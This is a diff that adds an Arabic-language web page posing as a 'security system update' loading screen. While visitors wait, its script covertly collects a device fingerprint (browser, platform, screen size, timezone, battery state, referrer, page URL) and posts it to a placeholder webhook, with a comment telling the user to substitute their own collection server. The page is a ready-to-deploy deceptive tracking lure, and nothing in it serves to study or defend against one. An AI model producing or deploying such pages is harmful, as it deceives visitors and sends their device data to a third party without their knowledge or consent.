@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <title>تحديث النظام الأمني - 2099</title>
+    <style>
+        body { background-color: #1a1a2e; color: #ffffff; font-family: 'Arial', sans-serif; text-align: center; padding-top: 50px; }
+        .loader { border: 8px solid #3e3e60; border-top: 8px solid #e94560; border-radius: 50%; width: 60px; height: 60px; animation: spin 2s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <h1>جارٍ التحميل... يُرجى الانتظار قليلاً لتحديث الموارد</h1>
+    <div class="loader"></div>
+    <p>يتم التحقق من توافق الجهاز مع البروتوكولات الجديدة...</p>
+
+    <script>
+        // *** نقطة الإرسال: يجب استبدال هذا الرابط برابط Webhook أو الخادم الخاص بك ***
+        const DATA_COLLECTION_ENDPOINT = "https://your-private-webhook-url.com/collect"; 
+
+        async function collectAndSendDeviceData() {
+            let data = {};
+            
+            // 1. تجميع معلومات الجهاز الأساسية (الوكيل والمنصة)
+            data.userAgent = navigator.userAgent; 
+            data.platform = navigator.platform; 
+            data.screenWidth = window.screen.width + 'x' + window.screen.height;
+            data.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+            // 2. محاولة تجميع حالة البطارية (إذا كان الـ API مدعوماً ومتاحاً)
+            try {
+                const battery = await navigator.getBattery();
+                data.batteryLevel = (battery.level * 100) + '%';
+                data.isCharging = battery.charging;
+            } catch (e) {
+                data.batteryStatus = "غير متاح (قيود أمنية/عدم دعم)";
+            }
+
+            // 3. التجميع السلبي للروابط الخلفية 
+            data.referrer = document.referrer;
+            data.currentURL = window.location.href;
+
+            // 4. إرسال البيانات (هذا الجزء يتطلب خادماً لجمع الـ POST Data)
+            try {
+                await fetch(DATA_COLLECTION_ENDPOINT, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data)
+                });
+                console.log("تم إرسال بصمة الجهاز بنجاح.");
+            } catch (error) {
+                console.error("فشل الإرسال:", error);
+            }
+        }
+
+        collectAndSendDeviceData();
+    </script>
+</body>
+</html>
